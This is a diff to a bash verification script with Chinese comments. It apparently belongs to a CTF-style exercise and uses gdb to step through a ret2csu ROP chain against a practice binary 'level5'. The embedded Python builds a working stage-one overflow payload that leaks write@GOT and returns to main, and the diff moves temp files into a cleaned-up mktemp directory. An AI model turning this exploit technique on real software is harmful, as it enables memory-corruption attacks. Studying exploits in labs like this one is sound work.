@@ -2,13 +2,18 @@
 # 在 gdb 中单步观察 ret2csu gadget 链：寄存器取值、rbx/rbp 循环控制、
 # rdi 低 32 位零扩展、call 返回后 0x38 字节栈平衡与最终 ret 目标。
 # 需要 gdb；输出重定向到 ../assets/run_gdb_gadgets.log
+set -uo pipefail
 echo '$ bash tools/verify_gdb.sh'
 cd "$(dirname "$0")/.." || exit 1
-set -e
+WORK_DIR="$(mktemp -d)"
+trap 'rm -rf -- "$WORK_DIR"' EXIT
+STAGE1="$WORK_DIR/stage1_gdb.bin"
+GDB_SCRIPT="$WORK_DIR/ret2csu_verify.gdb"
 
 # 1) 生成 gdb 用的第一阶段 payload：
 #    write(1, write_got, 8) 并回到 main；故意把 r15 高位置 1，验证 edi 赋值会清零高 32 位
-python3 - <<'PY'
+STAGE1="$STAGE1" python3 - <<'PY'
+import os
 from pwn import p64
 WRITE_GOT = 0x601018
 MAIN = 0x400587
@@ -19,13 +24,15 @@ payload = b'A' * 0x80 + b'B' * 8 + p64(CSU_POP)
 payload += p64(0) + p64(1) + p64(WRITE_GOT) + p64(8) + p64(WRITE_GOT) + p64(r15)
 payload += p64(CSU_CALL) + b'C' * 0x38 + p64(MAIN)
 assert len(payload) == 0x108
-open('/tmp/stage1_gdb.bin', 'wb').write(payload)
-print('[gen] /tmp/stage1_gdb.bin %d bytes, r15=%#x' % (len(payload), r15))
+path = os.environ['STAGE1']
+with open(path, 'wb') as f:
+    f.write(payload)
+print('[gen] %s %d bytes, r15=%#x' % (path, len(payload), r15))
 PY
 
 # 2) gdb 命令。断点均加条件，只看我们 payload 进入 gadget 链的那一次，
 #    忽略程序正常启动时 __libc_start_main -> __libc_csu_init 的执行。
-cat > /tmp/ret2csu_verify.gdb <<'GDB'
+cat > "$GDB_SCRIPT" <<'GDB'
 set pagination off
 set confirm off
 set debuginfod enabled off
@@ -90,7 +97,7 @@ printf "\n[0x400624] 最终 ret 前: rsp=%p, [rsp]=%#lx -> 返回目标 main(0x4
 continue
 end
 
-run < /tmp/stage1_gdb.bin > /dev/null
+run < @STAGE1@ > /dev/null
 
 echo \n===== 4) 程序停止原因（第一阶段返回 main 后, main 再次 read 遇到 stdin EOF, 最终在垃圾 rbp 上崩溃, 属预期）=====\n
 info program
@@ -98,4 +105,5 @@ bt 3
 quit
 GDB
 
-gdb --batch -x /tmp/ret2csu_verify.gdb ./level5 2>&1
+sed -i "s|@STAGE1@|$STAGE1|g" "$GDB_SCRIPT"
+gdb --batch -x "$GDB_SCRIPT" ./level5 2>&1
